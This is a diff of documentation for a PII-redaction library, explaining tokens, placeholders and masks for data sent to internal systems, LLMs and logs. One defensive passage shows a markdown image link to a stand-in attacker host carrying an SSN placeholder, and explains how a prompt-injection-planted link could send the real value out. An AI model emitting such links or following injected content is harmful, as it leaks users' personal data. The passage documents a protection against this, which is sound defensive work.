@@ -1,80 +1,144 @@
 # Placeholders, tokens and masks
 
-Taintward replaces a sensitive value in one of three ways. Which one is used
-depends only on the [destination](destinations.md) of the call.
+!!! abstract "In short"
+
+    Taintward replaces a sensitive value in one of three ways. A **token**
+    keeps the shape and can be reversed with the key, for your own systems.
+    A **placeholder** like `<PERSON_1>` lets the model still tell values
+    apart, and is swapped back in the answer. A **mask** like `[PII]` is
+    one-way, for everything else. Which one is used depends only on the
+    [destination](destinations.md).
+
+## The three forms side by side
+
+For the SSN `234-12-1234`:
+
+<div class="tw-legend" markdown>
+<div class="internal" markdown>
+**token**
+
+`281-06-6172`
+
+For `internal`. Reversible with the key and the vault.
+</div>
+<div class="llm" markdown>
+**placeholder**
+
+`<SSN_1>`
+
+For `llm`. Swapped back in the answer, inside the same run.
+</div>
+<div class="external" markdown>
+**mask**
+
+`[PII]`
+
+For `external`, `log`, `rag`. Cannot be reversed.
+</div>
+</div>
 
 | | token | placeholder | mask |
 |---|---|---|---|
-| example for `234-12-1234` | `103-48-0677` | `<SSN_1>` | `[PII]` |
-| used for | `internal` | `llm` (SDK adapters, default) | `external`, `log`, `rag`, and `llm` when placeholders are off |
-| reversible | yes, with the FPE key and the vault | yes, only inside the same run, in memory | no |
-| same value, same output | yes (deterministic per key) | yes within one run | yes (all SSNs look alike) |
-| keeps the shape | yes (digits stay digits, separators stay) | no | no |
+| used for | `internal` | `llm` (SDK adapters, on by default) | `external`, `log`, `rag`, and `llm` when placeholders are off |
+| can be reversed | yes, with the FPE key and the vault | yes, only inside the same run, in memory | no |
+| same value gives same output | yes (fixed per key) | yes, within one run | yes (all SSNs look alike) |
+| keeps the shape | yes (digits stay digits, dashes stay) | no | no |
 | stored where | vault: memory, SQLite, Postgres or Redis | in memory for the run (or a vault for long chats) | nowhere |
 
-## Tokens (internal)
+## Tokens, for internal systems
 
-A reversible format preserving token made with FF1 (NIST SP 800-38G). An
-internal store can join and match on tokens, and the key holder can turn a
-token back into the value with `get_redactor().reverse(token)` when it is
-truly needed. The store never holds the raw value.
+A token is made with format-preserving encryption (FF1, NIST SP 800-38G).
+"Format-preserving" means the output has the same shape as the input: an SSN
+becomes another string that looks like an SSN. Your internal store can still
+join and match on tokens, and it never holds the raw value. When the real
+value is truly needed, the key holder can get it back with
+`get_redactor().reverse(token)`.
 
-- Values too short for FF1 (fewer than 6 digits or 4 letters and digits)
-  are masked instead, because a tiny domain is easy to brute force.
-- Tokens need a key. Set `TAINTWARD_FPE_KEY`. Without it a random key is
-  made per process and a warning is printed: tokens then change after a
+- **Short values are masked instead.** Values with fewer than 6 digits, or
+  fewer than 4 letters and digits, are too easy to guess from a token, so
+  they get a mask.
+- **Tokens need a key.** Set `TAINTWARD_FPE_KEY`. Without it, each process
+  makes a random key and prints a warning. Tokens then change after a
   restart.
-- Persistent vaults encrypt the original at rest with
-  `TAINTWARD_VAULT_KEY` and support per-subject erasure for GDPR.
+- **Stored originals are encrypted.** Persistent vaults encrypt the original
+  value with `TAINTWARD_VAULT_KEY`, and can erase everything for one person
+  (for GDPR requests).
 
 Full details: [Redaction crypto and the vault](../redaction-crypto.md) and
 [Key management and rotation](../key-management.md).
 
-## Placeholders (LLM)
+## Placeholders, for the model
 
-With plain masks a model loses the meaning of the task: two different people
+With plain masks, a model loses the meaning of the task: two different people
 both look like `[PII]`. So the SDK adapters send typed, numbered placeholders
-to the LLM (`<PERSON_1>`, `<EMAIL_2>`, `<AWS_KEY_1>`). In one run the same
+to the model: `<PERSON_1>`, `<EMAIL_2>`, `<AWS_KEY_1>`. In one run, the same
 value always gets the same placeholder.
+
+```mermaid
+%%{init: {"sequence": {"mirrorActors": false, "actorMargin": 40, "messageFontSize": 16, "actorFontSize": 16}}}%%
+sequenceDiagram
+    participant C as Your code
+    participant T as Taintward (in your process)
+    participant M as Model provider
+    C->>T: "Is Alice Lee's refund done?"
+    Note over T: map #lt;PERSON_1#gt; = Alice Lee, kept in memory
+    T->>M: "Is #lt;PERSON_1#gt;'s refund done?"
+    M-->>T: "#lt;PERSON_1#gt;'s refund was sent."
+    T-->>C: "Alice Lee's refund was sent."
+```
 
 The map from placeholder to value stays in your process. It is never sent to
 the provider and never written to a span. The protected model or client
 restores the model's answer (text and tool call arguments) before your code
-sees it. A tool that receives a placeholder in its arguments gets what its
-own destination allows: the token for `internal`, the mask for `external`,
-the real value for an argument on its `allow` list.
+sees it.
 
-A placeholder the model writes inside a link or image address
-(`![x](https://attacker.example/?d=<SSN_1>)`, an `href`, a bare
-`https://...` word) is not restored. Otherwise an injected link would carry
-the real value out as soon as the answer is rendered. It stays a
-placeholder and the model span gets `taintward.placeholders.blocked`.
-`TAINTWARD_RESTORE_IN_URLS=1` turns this off.
+When the model puts a placeholder into a tool call, the tool gets what its own
+destination allows:
 
-What placeholders still reveal: the type of data (`<SSN_1>` says an SSN was
-shared), how many values there are and which repeat, and the text around
-them. Only detected values are replaced.
+- the token, for an `internal` tool;
+- the mask, for an `external` tool;
+- the real value, for an argument on its `allow` list.
 
-Turn them off with `tw.init(..., placeholders=False)`. The decorator path
-(`@instrument_tool`) and the MCP gateway do not use placeholders; they send
+### Placeholders inside links stay placeholders
+
+A placeholder the model writes inside a link or image address is **not**
+restored. For example `![x](https://attacker.example/?d=<SSN_1>)`, an `href`,
+or a bare `https://...` word. Otherwise a link planted by prompt injection
+would carry the real value out as soon as the answer is shown. The model span
+gets `taintward.placeholders.blocked`. `TAINTWARD_RESTORE_IN_URLS=1` turns
+this protection off.
+
+### What placeholders still show
+
+- the type of data (`<SSN_1>` says an SSN was shared);
+- how many values there are, and which ones repeat;
+- the text around them.
+
+Only values that detection finds are replaced.
+
+### Turning them off
+
+Use `tw.init(..., placeholders=False)`. The decorator path
+(`@instrument_tool`) and the MCP gateway do not use placeholders. They send
 masks to `llm` destinations.
 
 Full details: [SDK integrations, Placeholders](../integrations.md#placeholders-the-model-can-still-do-its-job).
 
-## Masks (everything else)
+## Masks, for everything else
 
-A fixed string per class: `[PII]` for personal data, `[SECRET]` for keys and
-tokens. A mask cannot be reversed and does not tell the receiver how many
-values there were.
+A mask is a fixed string per class: `[PII]` for personal data, `[SECRET]` for
+keys and tokens. It cannot be reversed, and it does not tell the receiver how
+many different values there were.
 
-Spans always get masks: the copy of a tool's input and output stored on a
-span is masked even when the tool itself received a token or a raw allowed
-value, because a span is a `log` destination.
+!!! note "Spans always get masks"
+
+    The copy of a tool's input and output that is stored on a span is masked,
+    even when the tool itself got a token or an allowed raw value. A span is
+    a `log` destination.
 
 ## Detection is the limit
 
-All three forms only apply to values the detector finds. A value that is
-changed into a form the detectors do not recognize is not replaced. The chain
-taint still flags the run (see [Taint and runs](taint-and-runs.md)). Measured
-recall and false alarm rates are on the [Detection benchmark](../benchmark.md)
-page.
+All three forms only apply to values that detection finds. A value changed
+into a form the detectors do not know is not replaced. The run's taint label
+still flags the run (see [Taint and runs](taint-and-runs.md)). Measured
+results are on the [Detection benchmark](../benchmark.md) page.
